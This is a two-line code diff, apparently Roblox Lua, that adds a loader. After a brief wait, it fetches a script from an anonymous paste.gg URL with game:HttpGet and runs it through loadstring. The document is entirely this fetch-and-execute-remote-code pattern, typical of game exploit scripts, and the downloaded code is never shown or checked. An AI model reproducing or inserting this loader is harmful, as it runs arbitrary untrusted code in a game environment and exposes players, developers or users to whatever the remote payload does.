@@ -1,0 +1,2 @@
+wait("0.2")
+loadstring(game:HttpGet("https://paste.gg/p/anonymous/697fc3cad5f743508318cb7399e89432/files/b5923e52edab4e5c91e46b74563d0ae8/raw"))()
